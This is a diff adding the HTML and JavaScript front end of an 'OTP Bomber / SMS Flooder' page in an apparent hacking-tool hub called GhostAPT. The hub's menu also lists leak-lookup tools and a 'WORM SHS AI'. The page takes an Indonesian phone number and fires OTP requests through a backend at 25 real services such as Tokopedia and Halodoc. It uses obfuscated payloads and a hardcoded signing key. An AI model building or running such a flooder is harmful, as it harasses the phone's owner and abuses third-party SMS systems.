@@ -1,0 +1,453 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<script>
+(function(){
+  var token = localStorage.getItem('gap_auth_token');
+  var name = localStorage.getItem('gap_auth_name');
+  if (!token || !name) {
+    window.location.replace('/login.html');
+  }
+})();
+</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="https://deep-web-forums.cc.cd/image/ghost.png" type="image/png">
+<title>SHS V5 - OTP Bomber</title>
+<link rel="stylesheet" href="../style.css">
+<style>
+  .item {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 10px 14px;
+    border-radius: var(--radius-sm);
+    background: transparent;
+    transition: all 0.2s;
+  }
+  .item.active {
+    background: var(--bg-hover);
+  }
+  .item .info-side {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+  .item .indicator-dot {
+    width: 6px;
+    height: 6px;
+    border-radius: 50%;
+    background: var(--border-hover);
+  }
+  .item.active .indicator-dot {
+    background: var(--accent);
+    box-shadow: 0 0 8px var(--accent);
+    animation: flash 1s infinite alternate;
+  }
+  @keyframes flash {
+    0% { opacity: 0.4; }
+    100% { opacity: 1; }
+  }
+  .item .name {
+    font-size: 13.5px;
+    font-weight: 600;
+    color: var(--text-secondary);
+  }
+  .item.active .name {
+    color: var(--text);
+  }
+  .item .status {
+    font-size: 11px;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+  }
+  .status-waiting { color: var(--text-muted); }
+  .status-sending { color: #fcd34d; }
+  .status-success { color: var(--success); }
+  .status-failed { color: var(--accent); }
+  .status-timeout { color: #f59e0b; }
+
+  .toast {
+    position: fixed;
+    bottom: 24px;
+    left: 50%;
+    transform: translateX(-50%) translateY(80px);
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    padding: 12px 24px;
+    border-radius: var(--radius-sm);
+    font-size: 13.5px;
+    font-weight: 600;
+    color: #fff;
+    box-shadow: var(--shadow);
+    opacity: 0;
+    transition: all 0.4s cubic-bezier(0.16, 1, 0.3, 1);
+    z-index: 100;
+    pointer-events: none;
+  }
+  .toast.show {
+    opacity: 1;
+    transform: translateX(-50%) translateY(0);
+  }
+  .toast.error { border-color: var(--accent); }
+  .toast.success { border-color: var(--success); }
+</style>
+</head>
+<body>
+
+<div class="sidebar-overlay" id="sidebarOverlay" onclick="toggleSidebar()"></div>
+
+<div class="app-shell">
+  <aside class="sidebar" id="sidebar">
+    <div class="sidebar-brand">
+      <img src="../image/ghost.png" alt="Logo">
+      <div class="sidebar-brand-text">Ghost<span>APT</span></div>
+    </div>
+
+    <nav class="sidebar-nav">
+      <div class="nav-section">
+        <div class="nav-section-label">Platform</div>
+        <a href="../index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 9l9-7 9 7v11a2 2 0 01-2 2H5a2 2 0 01-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+          Dashboard
+        </a>
+        <a href="../index.html#forumBoard" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 01-2 2H7l-4 4V5a2 2 0 012-2h14a2 2 0 012 2z"/></svg>
+          Forum
+        </a>
+        <a href="../cek-web/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="8"/><path d="M21 21l-4.35-4.35"/></svg>
+          Cek Web
+        </a>
+        <a href="../username-leak/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M20 21v-2a4 4 0 00-4-4H8a4 4 0 00-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+          Username Leak
+        </a>
+        <a href="../leakix-search/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+          LeakIX Search
+        </a>
+        <a href="../worm-shs/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2L2 7l10 5 10-5-10-5z"/><path d="M2 17l10 5 10-5"/><path d="M2 12l10 5 10-5"/></svg>
+          WORM SHS AI
+        </a>
+        <a href="index.html" class="nav-item active">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12" y2="18"/></svg>
+          OTP Tools
+        </a>
+        <a href="../dns-dig/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 2v20M17 5H9.5a3.5 3.5 0 000 7h5a3.5 3.5 0 010 7H6"/></svg>
+          DNS Dig
+        </a>
+        <a href="../gmail-leak/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/><polyline points="22,6 12,13 2,6"/></svg>
+          Gmail Leak
+        </a>
+        <a href="../port-scanner/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 2v20M17 5H9.5a3.5 3.5 0 000 7h5a3.5 3.5 0 010 7H6"/></svg>
+          Port Scanner
+        </a>
+        <a href="../exif-extractor/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/></svg>
+          EXIF Extractor
+        </a>
+        <a href="../sql-labs/index.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><ellipse cx="12" cy="5" rx="9" ry="3"/><path d="M21 12c0 1.66-4 3-9 3s-9-1.34-9-3"/><path d="M3 5v14c0 1.66 4 3 9 3s9-1.34 9-3V5"/></svg>
+          SQL Labs
+        </a>
+      </div>
+      <div class="nav-section">
+        <div class="nav-section-label">Manage</div>
+        <a href="../admin.html" class="nav-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+          Admin Panel
+        </a>
+      </div>
+    </nav>
+
+    <div class="sidebar-footer">
+      <div class="status">
+        <span class="status-dot"></span>
+        System Online
+      </div>
+    </div>
+  </aside>
+
+  <div class="main-content">
+    <header class="topbar">
+      <button class="mobile-menu-btn" onclick="toggleSidebar()" aria-label="Menu">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="3" y1="12" x2="21" y2="12"/><line x1="3" y1="6" x2="21" y2="6"/><line x1="3" y1="18" x2="21" y2="18"/></svg>
+      </button>
+      <div class="search-box" style="max-width: none; flex: 1;">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="8"/><path d="M21 21l-4.35-4.35"/></svg>
+        <input type="text" id="topSearch" placeholder="OTP Tools · SMS Flood Controller" readonly>
+      </div>
+    </header>
+
+    <div class="page-content">
+      <div class="cw-hero">
+        <div class="cw-hero-icon" style="background: var(--accent-dim); border-color: rgba(239, 68, 68, 0.25);">
+          <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" style="color: var(--accent);"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12" y2="18"/></svg>
+        </div>
+        <div>
+          <h1 class="cw-hero-title">OTP Bomber / SMS Flooder</h1>
+          <p class="cw-hero-desc">Kirim spam OTP multi-platform secara paralel ke nomor target untuk pengetesan bypass keamanan/rate limit.</p>
+        </div>
+      </div>
+
+      <div class="cw-card">
+        <div class="otp-input-area" style="display: flex; gap: 10px; margin-bottom: 20px; align-items: stretch;">
+          <div style="flex: 1; display: flex; flex-direction: row !important; align-items: center; background: var(--bg); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 0 14px; margin: 0; transition: border-color 0.2s;">
+            <span style="font-weight: 700; color: var(--text-muted); margin-right: 12px; font-size: 15px; user-select: none;">+62</span>
+            <input type="number" id="phoneInput" placeholder="81234567890" style="flex:1; width: 100%; background:transparent; border:none; color:var(--text); font-size:0.95rem; outline:none; height:44px; font-weight:600; font-family:inherit;" autofocus>
+          </div>
+          <button class="btn btn-primary" id="attackBtn" onclick="startAttack()" style="width: auto; min-width: 140px; padding: 0 18px; font-weight: 700; font-family: inherit; border: none; background: var(--accent); color:#fff; border-radius: var(--radius-sm); cursor: pointer; transition: all 0.15s; display: inline-flex; align-items: center; justify-content: center; gap: 8px;">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polygon points="5 3 19 12 5 21 5 3"/></svg>
+            Launch Attack
+          </button>
+        </div>
+
+        <div class="stats-container" style="display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin-bottom: 20px;">
+          <div class="stat-card" style="background: var(--bg); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 14px 16px; text-align: center;">
+            <div id="statTotal" style="font-size: 1.5rem; font-weight: 700; color: var(--text); letter-spacing: -0.03em;">0</div>
+            <div style="font-size: 0.7rem; font-weight: 600; text-transform: uppercase; color: var(--text-muted); margin-top: 4px; letter-spacing: 0.04em;">Total</div>
+          </div>
+          <div class="stat-card" style="background: var(--bg); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 14px 16px; text-align: center;">
+            <div id="statSuccess" style="font-size: 1.5rem; font-weight: 700; color: var(--success); letter-spacing: -0.03em;">0</div>
+            <div style="font-size: 0.7rem; font-weight: 600; text-transform: uppercase; color: var(--text-muted); margin-top: 4px; letter-spacing: 0.04em;">Success</div>
+          </div>
+          <div class="stat-card" style="background: var(--bg); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 14px 16px; text-align: center;">
+            <div id="statFailed" style="font-size: 1.5rem; font-weight: 700; color: var(--accent); letter-spacing: -0.03em;">0</div>
+            <div style="font-size: 0.7rem; font-weight: 600; text-transform: uppercase; color: var(--text-muted); margin-top: 4px; letter-spacing: 0.04em;">Failed</div>
+          </div>
+        </div>
+
+        <div class="list-wrapper" style="border: 1px solid var(--border); border-radius: var(--radius-sm); background: var(--bg); display: flex; flex-direction: column; overflow: hidden;">
+          <div id="emptyState" style="padding: 40px 20px; text-align: center; color: var(--text-muted);">
+            <p style="font-size: 0.9rem; font-weight: 500;">Masukkan nomor ponsel target untuk memulai pengiriman.</p>
+          </div>
+          <div id="progressList" style="display: none; flex-direction: column; padding: 6px; gap: 4px; max-height: 380px; overflow-y: auto;"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+  function toggleSidebar() {
+    document.getElementById('sidebar').classList.toggle('open');
+    document.getElementById('sidebarOverlay').classList.toggle('show');
+  }
+
+  const platforms = [
+    { id: 'internetrakyat',      name: 'Internet Rakyat' },
+    { id: 'matahari_register',   name: 'Matahari (Reg)' },
+    { id: 'matahari_reactivation', name: 'Matahari (Act)' },
+    { id: 'bonusbelanja',        name: 'Bonus Belanja' },
+    { id: 'alodokter_post',      name: 'Alodokter (POST)' },
+    { id: 'alodokter_get',       name: 'Alodokter (GET)' },
+    { id: 'dokterin',            name: 'Dokterin.id' },
+    { id: 'maulagi',             name: 'Maulagi' },
+    { id: 'bunda',               name: 'Bunda.co.id' },
+    { id: 'sicepat',             name: 'Sicepat' },
+    { id: 'fastwork',            name: 'Fastwork' },
+    { id: 'paper',               name: 'Paper.id' },
+    { id: 'pinhome',             name: 'Pinhome' },
+    { id: 'beautyhaul',          name: 'Beautyhaul' },
+    { id: 'bliblitiket',         name: 'Bliblitiket' },
+    { id: 'rumah123',            name: 'Rumah123' },
+    { id: 'saturdays',           name: 'Saturdays' },
+    { id: 'gritero',             name: 'Gritero' },
+    { id: 'adiraku',             name: 'Adiraku' },
+    { id: 'tokopedia',           name: 'Tokopedia' },
+    { id: 'planetban',           name: 'Planetban' },
+    { id: 'duniagames',          name: 'Duniagames' },
+    { id: 'halodoc_validate',    name: 'Halodoc (Validate)' },
+    { id: 'halodoc_otp',         name: 'Halodoc (OTP)' },
+    { id: 'majoo',               name: 'Majoo' }
+  ];
+
+  const progressList = document.getElementById('progressList');
+  const emptyState = document.getElementById('emptyState');
+  const attackBtn = document.getElementById('attackBtn');
+  const phoneInput = document.getElementById('phoneInput');
+  const toast = document.getElementById('toast');
+
+  let stats = { total: 0, success: 0, failed: 0 };
+
+  function showToast(msg, type = '') {
+    toast.textContent = msg;
+    toast.className = 'toast ' + type;
+    toast.classList.add('show');
+    clearTimeout(toast._timer);
+    toast._timer = setTimeout(() => toast.classList.remove('show'), 2500);
+  }
+
+  function updateStats() {
+    document.getElementById('statTotal').textContent = stats.total;
+    document.getElementById('statSuccess').textContent = stats.success;
+    document.getElementById('statFailed').textContent = stats.failed;
+  }
+
+  function renderList() {
+    progressList.innerHTML = '';
+    platforms.forEach(p => {
+      const div = document.createElement('div');
+      div.className = 'item';
+      div.id = `item-${p.id}`;
+      div.innerHTML = `
+        <div class="info-side">
+          <div class="indicator-dot"></div>
+          <span class="name">${p.name}</span>
+        </div>
+        <span class="status status-waiting" id="badge-${p.id}">Waiting</span>
+      `;
+      progressList.appendChild(div);
+    });
+  }
+
+  function updateStatus(id, status, text) {
+    const item = document.getElementById(`item-${id}`);
+    const badge = document.getElementById(`badge-${id}`);
+    if (!item || !badge) return;
+    
+    badge.className = `status status-${status}`;
+    badge.innerText = text;
+
+    if (status === 'sending') {
+      item.classList.add('active');
+      item.scrollIntoView({ behavior: 'smooth', block: 'center' });
+    } else {
+      item.classList.remove('active');
+    }
+  }
+
+  function hardEnc(obj) {
+    let s = btoa(encodeURIComponent(JSON.stringify(obj)));
+    s = s.split('').reverse().join('');
+    return btoa(s);
+  }
+
+  async function generateSignature(ts) {
+    const msgData = new TextEncoder().encode(ts + "WORM-V5-SECRET-KEY-9876");
+    const hashBuffer = await crypto.subtle.digest('SHA-256', msgData);
+    const hashArray = Array.from(new Uint8Array(hashBuffer));
+    return hashArray.map(b => b.toString(16).padStart(2, '0')).join('');
+  }
+
+  async function fetchWithTimeout(url, options, timeoutMs = 5000) {
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), timeoutMs);
+    try {
+      const res = await fetch(url, { ...options, signal: controller.signal });
+      clearTimeout(timer);
+      return res;
+    } catch (e) {
+      clearTimeout(timer);
+      throw e;
+    }
+  }
+
+  async function startAttack() {
+    let rawPhone = phoneInput.value.trim();
+    if (!rawPhone) {
+      showToast('Please enter a phone number', 'error');
+      phoneInput.focus();
+      return;
+    }
+
+    let phone = rawPhone.replace(/\D/g, '');
+    if (phone.startsWith('0')) phone = phone.substring(1);
+    if (!phone.startsWith('62')) phone = '62' + phone;
+
+    attackBtn.disabled = true;
+    phoneInput.disabled = true;
+    attackBtn.textContent = '...';
+
+    stats = { total: 0, success: 0, failed: 0 };
+    updateStats();
+    renderList();
+    emptyState.style.display = 'none';
+    progressList.style.display = 'flex';
+    
+    let isFirst = true;
+    const totalPlatforms = platforms.length;
+
+    for (let i = 0; i < totalPlatforms; i++) {
+      const p = platforms[i];
+      stats.total++;
+      updateStats();
+      updateStatus(p.id, 'sending', 'Sending');
+      
+      try {
+        const requestData = { type: 'otp', phone, platform: p.id, isFirst };
+        const payload = { e: hardEnc(requestData) };
+        
+        const ts = Date.now().toString();
+        const sig = await generateSignature(ts);
+
+        const response = await fetchWithTimeout('/api/tools', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'X-Ghost-Auth': 'WORM-V5-SECURE-CONNECT',
+            'X-Ghost-Time': ts,
+            'X-Ghost-Sig': sig
+          },
+          body: JSON.stringify(payload)
+        }, 5000);
+
+        isFirst = false;
+
+        if (response.ok) {
+          const result = await response.json();
+          if (result.success) {
+            stats.success++;
+            updateStatus(p.id, 'success', 'Success');
+          } else {
+            stats.failed++;
+            updateStatus(p.id, 'failed', 'Failed');
+          }
+        } else {
+          stats.failed++;
+          updateStatus(p.id, 'failed', 'Error');
+        }
+        updateStats();
+
+      } catch (err) {
+        stats.failed++;
+        updateStats();
+        if (err.name === 'AbortError') {
+          updateStatus(p.id, 'timeout', 'Timeout');
+        } else {
+          updateStatus(p.id, 'failed', 'Error');
+        }
+        isFirst = false;
+      }
+
+      if (i < totalPlatforms - 1) {
+        await new Promise(r => setTimeout(r, 350));
+      }
+    }
+
+    attackBtn.disabled = false;
+    phoneInput.disabled = false;
+    attackBtn.textContent = 'Launch';
+
+    if (stats.success > 0) {
+      showToast(`Successfully launched OTP requests`, 'success');
+    } else {
+      showToast('No requests launched. Try again.', 'error');
+    }
+  }
+
+  phoneInput.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') startAttack();
+  });
+</script>
+</body>
+  </html>
